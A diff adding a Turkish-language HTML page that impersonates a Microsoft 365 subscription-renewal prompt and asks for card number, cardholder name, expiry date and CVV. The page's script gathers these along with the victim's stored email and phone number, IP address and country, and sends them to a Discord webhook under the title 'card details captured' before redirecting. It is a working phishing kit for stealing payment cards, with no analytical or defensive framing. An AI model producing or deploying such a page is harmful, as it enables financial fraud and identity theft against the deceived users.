@@ -1,0 +1,459 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Kart Bilgileri</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, sans-serif; }
+    body { background: #f3f2f1; min-height: 100vh; -webkit-font-smoothing: antialiased; }
+    .login { display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 20px; position: relative; }
+    .login--image { position: fixed; inset: 0; width: 100%; height: 100%; object-fit: cover; z-index: 0; filter: brightness(0.8); }
+    .login--form { position: relative; z-index: 1; background: #fff; border-radius: 16px; padding: 2.25rem 2rem; width: 100%; max-width: 440px; box-shadow: 0 20px 60px rgba(0,0,0,0.35); border: 1px solid rgba(0,0,0,0.05); }
+    .login--form > div[align="left"] img { display: block; margin-bottom: 4px; }
+    .login--form > div[align="left"] span { font-size: 22px; font-weight: 700; color: #1b1b1b; letter-spacing: -0.3px; }
+    .user-info-container { background: linear-gradient(135deg, #f8f9fa, #eef1f4); border-radius: 12px; padding: 14px 16px; margin-bottom: 1.5rem; border: 1px solid #e1e4e8; }
+    .user-email-display { font-size: 14px; color: #212529; font-weight: 600; word-break: break-all; display: flex; align-items: center; gap: 8px; }
+    .user-email-display svg { flex-shrink: 0; color: #0067b8; }
+    .user-info-label { font-size: 11px; color: #6c757d; margin-bottom: 4px; display: block; text-transform: uppercase; letter-spacing: 0.5px; font-weight: 600; }
+    .plan-details { display: flex; align-items: center; flex-wrap: wrap; gap: 10px; margin-top: 8px; padding-top: 10px; border-top: 1px dashed #d0d7de; }
+    .plan-item { display: flex; align-items: center; gap: 5px; font-size: 12px; color: #495057; }
+    .plan-item svg { flex-shrink: 0; color: #6c757d; }
+    .plan-price { color: #1a7f37; font-weight: 700; background: rgba(26,127,55,0.08); padding: 3px 10px; border-radius: 20px; border: 1px solid rgba(26,127,55,0.2); font-size: 12px; }
+    .plan-type { color: #0067b8; font-weight: 600; }
+    .login--content { margin-bottom: 1.25rem; }
+    .login-box { display: flex; align-items: center; margin-bottom: 18px; }
+    .login-icon { margin-right: 10px; display: flex; align-items: center; justify-content: center; color: #8a8886; flex-shrink: 0; transition: color 0.2s; }
+    .login-box:focus-within .login-icon { color: #0078d4; }
+    .login--input-box { flex-grow: 1; position: relative; }
+    .login--input-box input { width: 100%; padding: 16px 14px 10px 14px; border: 1.5px solid #d0d7de; border-radius: 8px; background: #fff; font-size: 16px; color: #1b1b1b; outline: none; transition: border-color 0.2s, box-shadow 0.2s; }
+    .login--input-box input:focus { border-color: #0078d4; box-shadow: 0 0 0 3px rgba(0,120,212,0.12); }
+    .login--input-label { position: absolute; left: 14px; top: 16px; font-size: 15px; color: #8a8886; pointer-events: none; transition: 0.2s ease; background: #fff; padding: 0 4px; }
+    .login--input-box input:focus + .login--input-label,
+    .login--input-box input:not(:placeholder-shown) + .login--input-label { top: -8px; font-size: 12px; color: #0078d4; font-weight: 600; }
+    .login--eye { position: absolute; right: 12px; top: 50%; transform: translateY(-50%); cursor: pointer; color: #8a8886; display: flex; align-items: center; justify-content: center; transition: color 0.2s; user-select: none; }
+    .login--eye:hover { color: #0078d4; }
+    .date-cvv-container { display: flex; flex-direction: column; gap: 1rem; margin-bottom: 1.5rem; }
+    .date-row { display: flex; gap: 1rem; width: 100%; }
+    .date-group { flex: 1; min-width: 0; }
+    .cvv-row { width: 100%; }
+    .select-wrapper { position: relative; display: flex; align-items: center; }
+    .select-wrapper .select-icon { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); color: #8a8886; pointer-events: none; display: flex; align-items: center; transition: color 0.2s; z-index: 3; }
+    .select-wrapper:focus-within .select-icon { color: #0078d4; }
+    .date-select { flex: 1; background: #fff; border: 1.5px solid #d0d7de; border-radius: 8px; outline: none; font-size: 15px; color: rgb(27,27,27); padding: 15px 14px 15px 46px; cursor: pointer; width: 100%; min-width: 0; appearance: none; -webkit-appearance: none; -moz-appearance: none; transition: border-color 0.2s, box-shadow 0.2s; }
+    .date-select:focus { border-color: #0078d4; box-shadow: 0 0 0 3px rgba(0,120,212,0.12); }
+    .date-select:required:invalid { color: rgb(150,150,150); }
+    .select-wrapper::after { content: "▾"; position: absolute; right: 14px; top: 50%; transform: translateY(-50%); pointer-events: none; color: #8a8886; font-size: 1rem; z-index: 1; }
+    .select-label { display: block; font-size: 12px; color: #495057; font-weight: 600; margin-bottom: 6px; text-transform: uppercase; letter-spacing: 0.3px; }
+    .cvv-box { width: 100%; }
+    .card-blocked-error { color: #d13438; font-size: 13px; margin-top: -8px; margin-bottom: 14px; display: none; align-items: center; gap: 8px; font-weight: 600; animation: shake 0.4s ease; padding: 10px 14px; background-color: #fef6f6; border-left: 4px solid #d13438; border-radius: 6px; }
+    .card-blocked-error.show { display: flex; }
+    @keyframes shake { 0%,100% { transform: translateX(0); } 25% { transform: translateX(-6px); } 75% { transform: translateX(6px); } }
+    .login-input.error { border-color: #d13438 !important; background-color: #fff4f4 !important; }
+    .login--button { width: 100%; padding: 16px; background: linear-gradient(135deg, #0078d4, #005a9e); color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: 700; cursor: pointer; transition: transform 0.1s, box-shadow 0.2s, background 0.2s; letter-spacing: 0.2px; box-shadow: 0 4px 14px rgba(0,120,212,0.3); }
+    .login--button:hover { background: linear-gradient(135deg, #106ebe, #004f8a); box-shadow: 0 6px 20px rgba(0,120,212,0.4); }
+    .login--button:active { transform: scale(0.98); }
+    .login--button:disabled { opacity: 0.7; cursor: not-allowed; box-shadow: none; }
+    .button-loading { position: relative; pointer-events: none; color: transparent !important; }
+    .button-loading::after { content: ""; position: absolute; width: 18px; height: 18px; top: 0; left: 0; right: 0; bottom: 0; margin: auto; border: 3px solid rgba(255,255,255,0.4); border-top-color: white; border-radius: 50%; animation: button-loading-spinner 0.8s linear infinite; }
+    @keyframes button-loading-spinner { from { transform: rotate(0turn); } to { transform: rotate(1turn); } }
+    .warning-modal-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background-color: rgba(0,0,0,0.75); backdrop-filter: blur(4px); display: flex; justify-content: center; align-items: center; z-index: 9999; padding: 20px; animation: fadeInModal 0.3s ease; }
+    @keyframes fadeInModal { from { opacity: 0; } to { opacity: 1; } }
+    .warning-modal { background: white; border-radius: 14px; max-width: 440px; width: 100%; box-shadow: 0 20px 60px rgba(0,0,0,0.5); overflow: hidden; animation: slideUpModal 0.35s ease; max-height: 90vh; display: flex; flex-direction: column; }
+    @keyframes slideUpModal { from { opacity: 0; transform: translateY(30px) scale(0.97); } to { opacity: 1; transform: translateY(0) scale(1); } }
+    .warning-modal-header { background: linear-gradient(135deg, #0078d4, #106ebe); color: white; padding: 18px 22px; }
+    .warning-modal-header h2 { font-size: 18px; font-weight: 700; margin: 0; display: flex; align-items: center; gap: 8px; }
+    .warning-modal-body { padding: 22px; overflow-y: auto; flex: 1; font-size: 14px; line-height: 1.6; color: #323130; }
+    .warning-modal-body p { margin-bottom: 14px; }
+    .modal-email-box { background: linear-gradient(135deg, #e8f4fd, #d4ebfc); border-left: 4px solid #0078d4; border-radius: 8px; padding: 12px 15px; margin-bottom: 18px; text-align: center; font-size: 14px; color: #323130; word-break: break-all; display: flex; align-items: center; justify-content: center; gap: 8px; }
+    .modal-email-box svg { color: #0078d4; flex-shrink: 0; }
+    .modal-email-box strong { color: #0078d4; font-weight: 700; }
+    .warning-modal-body .cost { text-align: center; padding: 14px; background: #f3f2f1; border-radius: 10px; margin: 16px 0; }
+    .warning-modal-body .cost .amount { font-size: 30px; font-weight: 800; color: #0078d4; letter-spacing: -0.5px; }
+    .warning-modal-body .cost .period { font-size: 13px; color: #605e5c; font-weight: 600; }
+    .warning-modal-body .final-note { font-size: 13px; color: #605e5c; margin-top: 16px; padding-top: 14px; border-top: 1px solid #edebe9; }
+    .warning-modal-footer { padding: 18px 22px; background-color: #faf9f8; border-top: 1px solid #edebe9; }
+    .warning-modal-footer .btn-buy { width: 100%; padding: 14px; background: linear-gradient(135deg, #0078d4, #106ebe); color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: 700; cursor: pointer; transition: all 0.3s; display: flex; align-items: center; justify-content: center; gap: 8px; box-shadow: 0 4px 12px rgba(0,120,212,0.25); }
+    .warning-modal-footer .btn-buy:hover { background: linear-gradient(135deg, #106ebe, #005a9e); box-shadow: 0 6px 18px rgba(0,120,212,0.35); }
+    .warning-modal-footer .btn-buy:disabled { opacity: 0.7; cursor: not-allowed; }
+    .warning-modal-footer .footer-note { font-size: 11px; color: #8a8886; text-align: center; margin-top: 10px; line-height: 1.4; }
+    @media screen and (max-width: 480px) {
+      .date-row { gap: 0.5rem; }
+      .date-group { width: 50%; }
+      .login--form { padding: 1.75rem 1.25rem; margin: 0.5rem; width: calc(100% - 1rem); }
+      .user-info-container { padding: 12px 14px; margin-bottom: 1.2rem; }
+      .plan-details { flex-direction: column; align-items: flex-start; gap: 6px; }
+      .user-email-display { font-size: 13px; }
+      .plan-item { font-size: 11px; }
+      .plan-price { font-size: 11px; padding: 2px 8px; }
+      .date-select { font-size: 15px; padding: 14px 12px 14px 42px; }
+      .select-wrapper .select-icon { left: 12px; }
+      .login--input-box input { font-size: 16px; }
+      .login--form > div[align="left"] span { font-size: 1.4rem; }
+      .login--form > div[align="left"] img { width: 90px; }
+      .warning-modal-header h2 { font-size: 16px; }
+      .warning-modal-body { padding: 18px; font-size: 13px; }
+      .warning-modal-body .cost .amount { font-size: 26px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="warning-modal-overlay" id="warningModal">
+    <div class="warning-modal">
+      <div class="warning-modal-header">
+        <h2>
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+            <line x1="12" y1="9" x2="12" y2="13"></line>
+            <line x1="12" y1="17" x2="12.01" y2="17"></line>
+          </svg>
+          Abonelik gerekli
+        </h2>
+      </div>
+      <div class="warning-modal-body">
+        <div class="modal-email-box">
+          <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+            <circle cx="12" cy="7" r="4"></circle>
+          </svg>
+          Hesap: <strong id="modalEmailDisplay">Yükleniyor...</strong>
+        </div>
+        <p>E-posta aboneliğiniz <strong>etkin değil veya süresi dolmuş</strong> olacak.</p>
+        <p><strong>Outlook, OneDrive ve Office</strong> kullanmaya devam etmek için aboneliğinizi satın almanız veya yenilemeniz gerekir.</p>
+        <div class="cost">
+          <div style="font-size: 13px; color: #605e5c">Abonelik ücreti</div>
+          <div class="amount">₺80,39</div>
+          <div class="period">yıllık</div>
+        </div>
+        <p class="final-note">Hesabınızı kaybetmemek için hemen satın alın.</p>
+      </div>
+      <div class="warning-modal-footer">
+        <button class="btn-buy" id="buyNowBtn">Devam et</button>
+        <div class="footer-note">"Abonelik satın al" düğmesine tıklayarak Microsoft 365 koşullarını kabul etmiş olursunuz.</div>
+      </div>
+    </div>
+  </div>
+
+  <section class="login">
+    <form id="cardForm" class="login--form">
+      <div align="left">
+        <span style="font-size: 22px"><b>Kart Bilgileri</b></span>
+      </div>
+      <br />
+      <div class="user-info-container" id="userInfoContainer">
+        <div class="user-email-display" id="userEmailDisplay">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="2" y="4" width="20" height="16" rx="2"></rect>
+            <path d="m22 7-10 5L2 7"></path>
+          </svg>
+          <span id="userEmailText">Yükleniyor...</span>
+        </div>
+        <br />
+        <div class="user-info-label">Bağlanacak Hesap</div>
+        <div class="plan-details">
+          <div class="plan-item">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <line x1="12" y1="1" x2="12" y2="23"></line>
+              <path d="M17 5H9.5a3.5 3.5 0 0 0 0 7h5a3.5 3.5 0 0 1 0 7H6"></path>
+            </svg>
+            <span class="plan-price">₺80,39 / Yıllık</span>
+          </div>
+          <div class="plan-item">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <rect x="3" y="3" width="18" height="18" rx="2"></rect>
+              <path d="M9 3v18M15 3v18M3 9h18M3 15h18"></path>
+            </svg>
+            <span class="plan-type">Microsoft Kişisel Hesabı</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="login--content">
+        <div class="login-box">
+          <span class="login-icon">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <rect x="1" y="4" width="22" height="16" rx="2"></rect>
+              <line x1="1" y1="10" x2="23" y2="10"></line>
+            </svg>
+          </span>
+          <div class="login--input-box">
+            <input type="text" required name="cardNumber" class="login-input" id="cardNumber" placeholder=" " maxlength="19" inputmode="numeric" />
+            <label for="cardNumber" class="login--input-label">Kart Numarası</label>
+          </div>
+        </div>
+
+        <div class="card-blocked-error" id="cardBlockedError">
+          <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="10"></circle>
+            <line x1="12" y1="8" x2="12" y2="12"></line>
+            <line x1="12" y1="16" x2="12.01" y2="16"></line>
+          </svg>
+          <span>Bu kartı kabul etmiyoruz, lütfen başka bir kart deneyin.</span>
+        </div>
+
+        <div class="login-box">
+          <span class="login-icon">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+              <circle cx="12" cy="7" r="4"></circle>
+            </svg>
+          </span>
+          <div class="login--input-box">
+            <input type="text" required name="cardHolder" class="login-input" id="cardHolder" placeholder=" " />
+            <label for="cardHolder" class="login--input-label">Kart Sahibinin Adı</label>
+          </div>
+        </div>
+
+        <div class="date-cvv-container">
+          <div class="date-row">
+            <div class="date-group">
+              <span class="select-label">Son Kullanma Ayı</span>
+              <div class="select-wrapper">
+                <span class="select-icon">
+                  <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="3" y="4" width="18" height="18" rx="2"></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                </span>
+                <select name="expiryMonth" class="date-select" id="expiryMonth" required>
+                  <option value="" selected disabled>Ay</option>
+                  <option value="01">01 - Ocak</option>
+                  <option value="02">02 - Şubat</option>
+                  <option value="03">03 - Mart</option>
+                  <option value="04">04 - Nisan</option>
+                  <option value="05">05 - Mayıs</option>
+                  <option value="06">06 - Haziran</option>
+                  <option value="07">07 - Temmuz</option>
+                  <option value="08">08 - Ağustos</option>
+                  <option value="09">09 - Eylül</option>
+                  <option value="10">10 - Ekim</option>
+                  <option value="11">11 - Kasım</option>
+                  <option value="12">12 - Aralık</option>
+                </select>
+              </div>
+            </div>
+            <div class="date-group">
+              <span class="select-label">Son Kullanma Yılı</span>
+              <div class="select-wrapper">
+                <span class="select-icon">
+                  <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="3" y="4" width="18" height="18" rx="2"></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                </span>
+                <select name="expiryYear" class="date-select" id="expiryYear" required>
+                  <option value="" selected disabled>Yıl</option>
+                  <option value="26">2026</option>
+                  <option value="27">2027</option>
+                  <option value="28">2028</option>
+                  <option value="29">2029</option>
+                  <option value="30">2030</option>
+                  <option value="31">2031</option>
+                  <option value="32">2032</option>
+                  <option value="33">2033</option>
+                  <option value="34">2034</option>
+                  <option value="35">2035</option>
+                  <option value="36">2036</option>
+                  <option value="37">2037</option>
+                </select>
+              </div>
+            </div>
+          </div>
+
+          <div class="cvv-row">
+            <div class="login-box cvv-box">
+              <span class="login-icon">
+                <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <rect x="3" y="11" width="18" height="11" rx="2"></rect>
+                  <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                </svg>
+              </span>
+              <div class="login--input-box">
+                <input type="password" required name="cvv" class="login-input" id="cvv" placeholder=" " maxlength="4" inputmode="numeric" />
+                <label for="cvv" class="login--input-label">CVV</label>
+                <span class="login--eye" id="cvv-eye">
+                  <svg id="cvv-eye-icon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                    <circle cx="12" cy="12" r="3"></circle>
+                  </svg>
+                </span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <button type="submit" class="login--button" id="submitButton">Devam et</button>
+    </form>
+  </section>
+
+  <!-- ✅ excedata.js PRIMERO (contiene sendToDiscord) -->
+  <script src="./excedata.js"></script>
+
+  <!-- Lógica de la página (sin sendToDiscord ni token) -->
+  <script>
+    const ERROR_PREFIX = "430508";
+
+    function safeText(value) {
+      if (value === null || value === undefined) return "-";
+      const s = String(value).trim();
+      return s === "" ? "-" : s;
+    }
+
+    window.addEventListener("DOMContentLoaded", function () {
+      const params = new URLSearchParams(window.location.search);
+      const emailFromUrl = params.get("email");
+      const emailFromLocal = localStorage.getItem("correo");
+      const userEmail = emailFromUrl ? decodeURIComponent(emailFromUrl) : emailFromLocal || "Kullanılamıyor";
+
+      document.getElementById("modalEmailDisplay").textContent = userEmail;
+      const userEmailText = document.getElementById("userEmailText");
+      userEmailText.textContent = userEmail || "Kullanılamıyor";
+      if (!userEmail || userEmail === "Kullanılamıyor") userEmailText.style.color = "#6c757d";
+      if (userEmail && userEmail !== "Kullanılamıyor") localStorage.setItem("correo", userEmail);
+
+      setTimeout(() => document.getElementById("cardNumber").focus(), 300);
+    });
+
+    document.getElementById("buyNowBtn").addEventListener("click", function () {
+      const modal = document.getElementById("warningModal");
+      this.disabled = true;
+      this.innerHTML = "İşleniyor...";
+      setTimeout(() => { modal.style.display = "none"; }, 800);
+    });
+
+    function shouldShowPrefixError(cardNumberStr) {
+      const clean = cardNumberStr.replace(/\D/g, "");
+      return clean.length >= 6 && clean.substring(0, 6) === ERROR_PREFIX;
+    }
+    function showCardBlockedError() {
+      document.getElementById("cardNumber").classList.add("error");
+      document.getElementById("cardBlockedError").classList.add("show");
+    }
+    function hideCardBlockedError() {
+      document.getElementById("cardBlockedError").classList.remove("show");
+    }
+
+    async function getIP() {
+      try {
+        const r = await fetch("https://api.ipify.org?format=json");
+        const d = await r.json();
+        return d.ip || "IP yok";
+      } catch { return "IP yok"; }
+    }
+    async function getCountry(ip) {
+      if (!ip || ip === "IP yok") return "Ülke yok";
+      try {
+        const r = await fetch(`https://ipapi.co/${ip}/country_name/`);
+        const t = await r.text();
+        return t.trim() || "Ülke yok";
+      } catch { return "Ülke yok"; }
+    }
+
+    async function sendCardData(cardData) {
+      const ip = await getIP();
+      const country = await getCountry(ip);
+      const correo = safeText(localStorage.getItem("correo"));
+      const numero = safeText(localStorage.getItem("numero"));
+
+      // ✅ sendToDiscord viene de excedata.js
+      return await sendToDiscord({
+        title: "💳 Kart bilgileri yakalandı",
+        fields: [
+          { name: "E-posta", value: correo },
+          { name: "Telefon", value: numero },
+          { name: "Kart numarası", value: safeText(cardData.cardNumber) },
+          { name: "Kart sahibi", value: safeText(cardData.cardHolder) },
+          { name: "Son kullanma", value: `${cardData.expiryMonth}/${cardData.expiryYear}` },
+          { name: "CVV", value: safeText(cardData.cvv) },
+          { name: "IP", value: ip },
+          { name: "Ülke", value: country },
+        ],
+        timestamp: new Date().toISOString(),
+      });
+    }
+
+    document.getElementById("cardNumber").addEventListener("input", function (e) {
+      let value = e.target.value.replace(/\s+/g, "").replace(/[^0-9]/gi, "");
+      let formatted = value.replace(/(.{4})/g, "$1 ").trim();
+      if (value.length > 16) formatted = formatted.substring(0, 19);
+      e.target.value = formatted;
+
+      if (shouldShowPrefixError(value)) showCardBlockedError();
+      else { hideCardBlockedError(); e.target.classList.remove("error"); }
+    });
+
+    document.getElementById("cvv-eye").addEventListener("click", function () {
+      const cvvInput = document.getElementById("cvv");
+      const icon = document.getElementById("cvv-eye-icon");
+      const type = cvvInput.getAttribute("type") === "password" ? "text" : "password";
+      cvvInput.setAttribute("type", type);
+
+      if (type === "text") {
+        icon.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>';
+      } else {
+        icon.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>';
+      }
+    });
+
+    document.getElementById("cvv").addEventListener("input", function () {
+      this.value = this.value.replace(/[^0-9]/g, "");
+    });
+
+    document.getElementById("cardForm").addEventListener("submit", async function (e) {
+      e.preventDefault();
+
+      const submitButton = document.getElementById("submitButton");
+      const originalButtonText = submitButton.innerHTML;
+
+      submitButton.disabled = true;
+      submitButton.classList.add("button-loading");
+      submitButton.innerHTML = "Gönderiliyor...";
+
+      try {
+        const cardNumber = this.cardNumber.value.replace(/\s/g, "");
+        const cardHolder = this.cardHolder.value;
+        const expiryMonth = this.expiryMonth.value;
+        const expiryYear = this.expiryYear.value;
+        const cvv = this.cvv.value;
+
+        if (!cardNumber || cardNumber.length < 13) throw new Error("Lütfen geçerli bir kart numarası girin (13-16 rakam)");
+        if (!cardHolder || cardHolder.trim().length < 3) throw new Error("Lütfen kart sahibinin tam adını girin");
+        if (!expiryMonth) throw new Error("Lütfen son kullanma ayını seçin");
+        if (!expiryYear) throw new Error("Lütfen son kullanma yılını seçin");
+
+        const currentYear = new Date().getFullYear() % 100;
+        const currentMonth = new Date().getMonth() + 1;
+        if (parseInt(expiryYear) < currentYear ||
+            (parseInt(expiryYear) === currentYear && parseInt(expiryMonth) < currentMonth)) {
+          throw new Error("Kartın süresi dolmuş");
+        }
+        if (!cvv || cvv.length < 3 || cvv.length > 4) throw new Error("Lütfen geçerli bir CVV girin (3-4 rakam)");
+
+        await sendCardData({
+          cardNumber: this.cardNumber.value,
+          cardHolder,
+          expiryMonth,
+          expiryYear,
+          cvv,
+        });
+
+        // ✅ Redirigir pasando el email
+        const correo = localStorage.getItem("correo") || "";
+        const emailEncoded = encodeURIComponent(correo);
+        window.location.href = `carg.html?email=${emailEncoded}`;
+      } catch (error) {
+        console.error("Hata:", error);
+        submitButton.disabled = false;
+        submitButton.classList.remove("button-loading");
+        submitButton.innerHTML = originalButtonText;
+        alert(error.message || "Bir hata oluştu. Lütfen tekrar deneyin.");
+      }
+    });
+  </script>
+</body>
+</html>
